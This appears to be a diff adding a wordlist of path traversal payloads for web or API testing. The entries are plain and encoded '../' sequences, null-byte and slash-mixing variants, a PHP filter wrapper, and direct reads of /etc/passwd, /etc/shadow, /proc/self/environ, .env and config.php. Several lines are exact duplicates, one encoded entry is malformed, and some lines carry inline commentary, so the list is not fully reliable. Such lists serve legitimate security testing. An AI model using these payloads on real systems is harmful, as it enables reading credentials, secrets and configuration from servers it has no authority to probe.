@@ -1,0 +1,28 @@
+../../../etc/passwd
+..\..\..\..\windows\win.ini
+../../../../../../etc/passwd
+....//....//....//etc/passwd
+..;/..;/..;/etc/passwd
+
+..%c0%af..%c0%afetc%c0%afpasswd
+..%e0%80%af..%e0%80%afetc%passwd
+
+../../../etc/passwd%00
+../../../etc/passwd%00.jpg
+....//....//....//etc/passwd        (strips "../" once → leaves "../")
+..../\../\../\etc/passwd
+..\/..\/..\/etc/passwd
+/var/www/html/../../../etc/passwd
+../../../etc/passwd%00
+../../../etc/passwd%00.jpg
+Absolute path / wrapper-based (PHP, common in API/web testing)
+php://filter/convert.base64-encode/resource=../../config.php
+file:///etc/passwd
+/etc/passwd
+/etc/shadow
+C:\Windows\win.ini
+C:\boot.ini
+/proc/self/environ
+WEB-INF/web.xml
+.env
+config.php
